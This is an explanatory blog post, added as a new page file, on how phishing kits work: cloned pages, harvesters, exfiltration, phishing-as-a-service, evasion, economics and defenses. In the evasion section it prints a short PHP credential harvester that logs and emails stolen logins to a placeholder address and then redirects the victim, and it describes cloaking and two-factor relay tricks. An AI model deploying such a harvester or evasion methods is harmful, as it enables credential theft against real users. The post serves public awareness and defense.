@@ -1,0 +1,143 @@
+import { Callout } from '@/components/Callout';
+
+A convincing phishing email arrives in your inbox. The logo is right, the wording is professional, the link points to what looks like your bank's login page. You type your password, press enter, and nothing happens — or rather, something invisible happens: your credentials fly off to a criminal's server. What most people never see is that the person who sent that email probably did not build any of it. They bought it. Somewhere in a shadowy online marketplace, a ready-made package called a phishing kit did almost all the work: the cloned login page, the credential-harvesting script, the email templates, the evasion tricks, even the dashboard where stolen passwords appear in real time. This post explains how phishing kits work — what is inside one, who builds them, who buys them, how the criminal supply chain is organized, and how defenders fight back against an industry that has industrialized deception.
+
+## What a phishing kit actually is
+
+A phishing kit is a zip file. That is the unglamorous truth behind one of the most effective weapons in cybercrime. Inside the zip are the files needed to run a fake version of a real website: HTML pages copied from the target, CSS and images to make the clone look right, a small script that collects whatever the victim types, and configuration files that tell the kit where to send the stolen data and how to behave.
+
+The kit's buyer — often someone with almost no technical skill — uploads those files to a compromised web server, or to a cheap hosting account bought with stolen payment details, and within minutes they have a working phishing site. The kit handles the hard parts: making the page look identical to the original, capturing usernames and passwords, forwarding the victim to the real site afterwards so nothing seems wrong, and hiding the whole operation from security scanners.
+
+Kits are usually built to impersonate one specific brand: a bank, a webmail provider, a cloud service, a delivery company, a social network. The most popular targets are the services whose login pages people visit every day, because familiarity is what makes the trick work. A kit for a major email provider might be downloaded thousands of times. A kit for a small regional bank might sell only a handful of copies — but to its buyers, those copies are worth far more, because the victims are concentrated and the fraud is harder to spot in the noise.
+
+## The anatomy of a kit
+
+Open a typical kit and you will find a predictable set of parts. The exact filenames change from kit to kit, but the anatomy is remarkably consistent, because every kit has to solve the same problems.
+
+The first part is the clone: the visible pages. These are usually copied directly from the real site using a simple scraping tool, then cleaned up so they work from the attacker's server. The images, fonts, and stylesheets are either hotlinked from the real site or bundled into the kit. Some kits go further and include multiple pages — a login page, a "verify your identity" page asking for a one-time code, even a fake "account locked" page — so the attack can harvest more than just a password. The best clones are pixel-perfect; the only reliable giveaway is the web address in the browser bar, which the victim rarely checks.
+
+The second part is the harvester: the code that receives the stolen data. When the victim submits the fake login form, the data is not sent to the real service. It is sent to a small script on the attacker's server, usually written in PHP, which records the username, password, IP address, browser details, and the time of submission. Many kits then do something clever: they redirect the victim to the real login page, so the victim assumes they mistyped their password and tries again — this time on the genuine site, where it works. The victim walks away thinking nothing happened. The harvester, meanwhile, has already done its job.
+
+The third part is the exfiltration channel: how the stolen data reaches the criminal. Some kits simply write the credentials to a text file on the server, and the buyer logs in later to collect them. More sophisticated kits send each stolen credential instantly — by email to an address controlled by the kit's author, or through a messaging API to a private chat channel. This instant delivery is a feature buyers pay for, because fresh credentials are valuable: a password stolen an hour ago is far more useful than one stolen a week ago, before the victim has had a chance to change it.
+
+The fourth part is the control panel. Many modern kits include a small web dashboard where the buyer can watch stolen credentials arrive in real time and see how many people visited the fake page. It looks, uncomfortably, like the analytics dashboard of a legitimate small business — because in structure, that is exactly what it is.
+
+<Callout title="The short version" tone="green">
+A phishing kit is a ready-made package — cloned pages, a credential-harvesting script, and a delivery channel — that lets someone with almost no technical skill run a professional phishing campaign. The kit is the product; the stolen passwords are the output; and the whole thing is sold like ordinary software, with updates, support, and reviews.
+</Callout>
+
+## The supply chain: who sells what to whom
+
+Phishing is not one criminal doing everything. It is a supply chain, and each link in the chain is a separate business. Understanding the chain matters, because it explains why shutting down one phishing site achieves so little: the factory that built the kit is still running.
+
+| Role in the chain | What they sell | Who buys it |
+| --- | --- | --- |
+| Kit developer | The phishing kit itself — cloned pages, harvester, evasion tricks | Kit resellers and direct buyers |
+| Kit reseller | The same kit, rebranded or bundled, often with setup help | Individual phishers |
+| Hosting provider | Bulletproof hosting or compromised servers to run the kit | Phishers who need a home for the fake site |
+| Email list broker | Lists of email addresses, often sorted by country or company | Phishers who need victims to contact |
+| Spam sender | Bulk email delivery, sometimes with inbox-evasion tricks | Phishers running large campaigns |
+| Initial access broker | Stolen credentials and network access, bought in bulk | Ransomware affiliates and fraudsters |
+| Money mule recruiter | People willing to move stolen money for a cut | Anyone who needs to cash out |
+
+The kit developer sits at the top of the chain and is often the most skilled person involved. Building a good kit takes real ability: you need to clone a site convincingly, write evasion code that defeats scanners, and keep the kit working as the target site changes its design. A popular kit can earn its developer a steady income for months, because every time the target redesigns its login page, the kit needs an update — and the developer sells the update.
+
+Resellers buy kits in bulk and sell them on at a markup, often on forums and messaging channels that function like dark-web app stores. The listings read like ordinary product pages: screenshots, feature lists, prices, and customer reviews. Some sellers offer a money-back guarantee. Some offer free updates for a month. The most successful sellers build a brand, and buyers learn to trust certain names the way shoppers trust certain shops.
+
+Below the resellers are the operators — the people who actually run the campaigns. Many of them are not hackers at all. They are small-time fraudsters who bought a kit, rented a server, bought an email list, and pressed send. Their skill is not technical; it is operational. They learn which subject lines get opened, which brands get the most clicks, and which countries' victims are most profitable. When one campaign is shut down, they buy another kit and start again.
+
+The final link is the cash-out. Stolen credentials are used directly — to drain a bank account, to take over an email account and reset other passwords, to send more phishing from a trusted address — or they are sold onward to other criminals. A single stolen login can pass through several hands before it is used, and each hand takes a cut. The kit developer, the reseller, the operator, and the buyer of the credentials all profit from the same victim.
+
+## Phishing as a service
+
+The most significant development in phishing over the last few years is the arrival of phishing as a service, usually shortened to PhaaS. Instead of selling a kit once, the operator rents out the whole phishing operation as a subscription. The customer pays a monthly fee, picks a brand to impersonate, and gets a working phishing site, email templates, and a dashboard — all hosted and maintained by the service. Some PhaaS platforms even handle the email sending.
+
+The model is borrowed directly from legitimate software. The customer gets a polished product with no setup, the operator gets recurring revenue, and the barrier to entry drops to almost nothing. The best-known PhaaS platforms have been taken down by law enforcement, but new ones appear quickly, because the model works so well. A subscription that costs less than a streaming service can put a professional phishing operation in anyone's hands.
+
+PhaaS also changes the economics of defense. When kits were sold as files, a security researcher could buy one, study it, and write detection rules for it. When the phishing site is generated on demand by a subscription service, every customer's site can be slightly different — different URLs, different page structures, different fingerprints. Detection becomes a race against a system that changes every time it is used.
+
+Some PhaaS platforms go further still, offering two-factor authentication bypass as a feature. The fake site does not just collect the password; it passes the victim's login attempt through to the real site in real time, captures the one-time code the victim enters, and uses it to log in before it expires. This is called an adversary-in-the-middle attack, and it defeats the security measure most people rely on. The victim sees nothing unusual. The criminal gets a live session.
+
+## How a kit evades detection
+
+A phishing site that is easy to find is a phishing site that gets shut down quickly, so kits invest heavily in evasion. The tricks fall into a few families, and understanding them explains why some phishing pages look perfectly innocent to a scanner but deadly to a human.
+
+The simplest trick is blocking the scanners. Security companies run automated crawlers that visit suspicious URLs and decide whether they are phishing. Kits check every visitor against lists of known scanner IP addresses and user agents. If the visitor looks like a scanner, the kit shows a blank page, or an error message, or a harmless decoy. If the visitor looks like a real person — a normal browser, a residential IP address, a plausible location — the kit shows the fake login page. The scanner reports the site as clean. The victim sees the trap.
+
+Another trick is cloaking by referrer. A kit may only show the phishing page to visitors who arrived by clicking a link in an email. Anyone who types the URL directly, or arrives from a search engine, sees something innocent. This makes the site very hard to investigate, because the analyst following up on a report sees nothing wrong.
+
+Kits also play games with the URL itself. The fake site might live on a domain that looks almost right — a single letter changed, a hyphen added, a different top-level domain. Or the kit might be hosted on a legitimate service that lets users publish pages for free, so the address starts with a trusted name. Some kits use open redirects on real websites to bounce victims from a genuine domain to the fake one. The address bar is the one place the deception cannot fully hide, which is why attackers work so hard to make it look boring.
+
+Then there is the code itself. Kit authors obfuscate their harvesting scripts so that automated analysis cannot easily tell what the code does. Variable names become random strings, the logic is split across files, and the interesting parts are encoded and decoded at runtime. A scanner looking for the string "password" in the code will not find it, because the word itself is hidden. Here is a simplified example of what obfuscated harvesting code looks like in principle — the real thing is usually longer and uglier:
+
+```php
+<?php
+// A simplified illustration of how a harvester handles a submission.
+// Real kit code is heavily obfuscated; this shows the logic, not the disguise.
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+    $entry = date('Y-m-d H:i:s') . ' | '
+           . $_SERVER['REMOTE_ADDR'] . ' | '
+           . ($_POST['user'] ?? '') . ' | '
+           . ($_POST['pass'] ?? '') . "\n";
+    file_put_contents('logs.txt', $entry, FILE_APPEND);
+    mail('collector@example.com', 'New login', $entry);
+    header('Location: https://real-bank.example.com/login');
+    exit;
+}
+?>
+```
+
+The final line is the cruellest touch: after stealing the password, the kit sends the victim to the real login page. The victim types their password again, logs in successfully, and never suspects a thing.
+
+Kits also defend themselves against other criminals. It is common for a kit to contain a backdoor that sends a copy of every stolen credential to the kit's author, even while the buyer believes they are the only one collecting them. The buyer is being phished by their own supplier. The criminal marketplace has the same trust problems as any marketplace — worse, because nobody can call the police.
+
+## The economics: who makes what
+
+Phishing kits are cheap, and that is the point. A basic kit might sell for the price of a pizza. A polished kit for a popular brand, with regular updates and support, might cost ten times that. A PhaaS subscription might run to a few hundred dollars a month for the premium tier. These are small numbers — but the returns are large, because a single successful campaign can harvest thousands of credentials, and each credential can be worth real money.
+
+The value of a credential depends on what it unlocks. An email login is valuable because email is the key to everything else: password resets for other services flow through the inbox. A bank login is valuable for obvious reasons. A corporate login is valuable because it can be the first step into a company's network, and access to a corporate network can be sold to ransomware groups for a large sum. The kit is cheap; the access it produces is not.
+
+## How defenders fight back
+
+Defenders have no single answer to phishing kits, so they fight on several fronts at once.
+
+- **Takedowns.** Security companies and brand owners work with hosting providers and domain registrars to remove phishing sites as fast as they appear. The fastest takedowns now happen in hours, not days. But a kit can be redeployed in minutes, so takedown is a treadmill, not a solution.
+- **Kit intelligence.** Researchers buy kits, dissect them, and extract fingerprints — distinctive strings, file structures, and behaviors that identify the kit. Those fingerprints feed detection systems that can recognize a new deployment of a known kit even when the URL is brand new. When a kit author updates their product, the researchers update the fingerprints.
+- **Email filtering.** Most phishing starts with an email, so email providers filter aggressively: checking sender authentication, scanning links, and quarantining messages that match known patterns. The best filters catch the vast majority of phishing mail before it reaches an inbox. The problem is the remainder — the campaigns that are new, targeted, or just unusual enough to slip through.
+- **Browser warnings.** Modern browsers check the sites you visit against lists of known phishing pages and show a full-screen warning when there is a match. These warnings stop many attacks cold. They are less effective against brand-new phishing sites that have not been reported yet, which is why kits are redeployed so often.
+- **Multi-factor authentication.** A stolen password is far less useful when logging in also requires a second factor the attacker does not have. Hardware security keys, which cannot be phished by a fake login page in the way one-time codes can, are the strongest option. PhaaS platforms that relay one-time codes in real time are the reason security experts increasingly recommend hardware keys over SMS codes.
+- **User training.** The last line of defense is the person looking at the screen. Training that teaches people to check the address bar, to be suspicious of urgency and unexpected login requests, and to navigate to a site directly instead of clicking a link, still prevents a large share of attacks. The best training uses real examples, including the kits' own tricks, so people recognize the pattern rather than memorizing a checklist.
+
+No single layer is enough. The sites that get taken down are replaced, the filters that catch one campaign miss the next, and the users who spot one trick fall for another. Defense works when the layers overlap — when the email filter catches most campaigns, the browser warning catches most of the rest, multi-factor authentication blunts the credentials that do get stolen, and training catches the cases the technology misses.
+
+## FAQ
+
+**Are phishing kits illegal to own?**
+
+In most countries, possessing a phishing kit with the intent to use it is illegal, and selling one is illegal too. The laws vary by jurisdiction, but the kit itself is a tool for fraud, and building, selling, or deploying one can lead to serious criminal charges. Security researchers who study kits do so under legal protections and with the aim of defense, not deployment.
+
+**How do researchers get hold of kits?**
+
+Kits are sold openly on criminal forums and messaging channels, and researchers buy them the same way criminals do — often using pseudonyms and cryptocurrency. Some kits also leak: a buyer resells one, a server is seized, or a kit is left on a compromised host where a researcher finds it. Once a kit is in researchers' hands, its fingerprints can be used to detect every deployment of it.
+
+**Why don't hosting providers just block all phishing kits?**
+
+Providers do remove phishing sites when they are reported, and the largest providers have automated detection. The problem is scale and speed: a kit can be deployed in minutes, and a new domain costs almost nothing. Providers cannot inspect every file on every server in advance, and attackers deliberately use providers in jurisdictions where enforcement is slow. Takedown is a race, and the attackers get a head start.
+
+**Can a phishing kit steal more than passwords?**
+
+Yes. Many kits harvest whatever the fake pages ask for: credit card numbers, national ID numbers, answers to security questions, and one-time codes. Some kits install malware on the victim's device as well, or trick the victim into installing a malicious app. The password is usually the first thing stolen, but it is rarely the last.
+
+**If I entered my password on a phishing page, what should I do?**
+
+Change the password immediately, from a device you trust, by navigating to the real site directly — never by clicking a link in an email. If you use the same password anywhere else, change those too. Turn on multi-factor authentication, ideally with a hardware key or an authenticator app. Check your account for unfamiliar activity, and tell the real service what happened so they can watch for abuse.
+
+**Do phishing kits work on mobile phones?**
+
+They work especially well on mobile phones. Small screens hide the full web address, making it harder to spot a fake domain. Mobile browsers show less security information, and people tap links quickly without the careful checking they might do on a desktop. Kits are often designed mobile-first for exactly this reason.
+
+## The bottom line
+
+A phishing kit is what happens when crime becomes a product. The cloning, the harvesting, the evasion, and the delivery are all packaged into a file that anyone can buy, and the supply chain around it — developers, resellers, hosting providers, list brokers, and cash-out specialists — works like any other industry, except that its product is deception and its customers are victims. That is why phishing does not go away: you cannot arrest a business model by taking down one website.
+
+The defense is not a single tool but a stack of them: fast takedowns, kit intelligence, email filtering, browser warnings, multi-factor authentication, and people who know what to look for. The most important thing to remember is the simplest one. The kit's whole trick depends on you arriving at a fake page through a link someone sent you. If you navigate to your bank, your email, or your cloud service yourself — typing the address or using a bookmark — the kit has nothing to hook. The most sophisticated phishing operation in the world cannot steal a password you never type into its page.
